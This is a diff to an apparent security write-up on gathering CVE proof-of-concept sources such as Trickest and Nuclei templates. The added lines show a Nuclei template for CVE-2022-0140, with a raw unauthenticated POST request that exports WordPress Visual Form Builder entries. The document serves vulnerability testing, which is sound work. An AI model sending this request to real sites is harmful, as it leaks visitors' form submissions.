@@ -20,7 +20,29 @@ Trickest collects new CVE data from an awesome github repository known as  [CVE 
 
 Next, They collect the references from the CVE data which hold URLs for POCs. On top of that Trickest uses find-gh-repo to collect POCs hosted on github and adds their URL to the repo. We can extract these POC URLs straight from Trickest instead of CVE list (It contains lesser number of POCs, lesser the number of POCs; lesser are the chances of of us testing for a CVE) for further processing.
 
-[The Nuclei project](https://github.com/projectdiscovery/nuclei) holds a lot of value for our use case. It contains easy to use [Yaml POCs](https://github.com/projectdiscovery/nuclei-templates/blob/master/cves/2022/CVE-2022-0140.yaml) for CVEs. So along with the POCs from Trickest we can also monitor the [Nuclei template repository](https://github.com/projectdiscovery/nuclei-templates) for POCs.
+[The Nuclei project](https://github.com/projectdiscovery/nuclei) holds a lot of value for our use case. It contains easy to use [Yaml POCs](https://github.com/projectdiscovery/nuclei-templates/blob/master/cves/2022/CVE-2022-0140.yaml) for CVEs. Example:
+
+```
+id: CVE-2022-0140
+
+info:
+  name: WordPress Visual Form Builder < 3.0.6 - Unauthenticated Information Disclosure
+  author: random-robbie
+  severity: medium
+...
+requests:
+  - raw:
+      - |
+        POST /wp-admin/admin.php?page=vfb-export HTTP/1.1
+        Host: {{Hostname}}
+        Referer: {{RootURL}}/wp-admin/admin.php?page=vfb-export
+        Content-Type: application/x-www-form-urlencoded
+        Origin: {{RootURL}}
+        vfb-content=entries&format=csv&entries_form_id=1&entries_start_date=0&entries_end_date=0&submit=Download+Export+File
+...
+```
+
+So along with the POCs from Trickest we can also monitor the [Nuclei template repository](https://github.com/projectdiscovery/nuclei-templates) for POCs.
 
 ### Classifying Web attacks
 
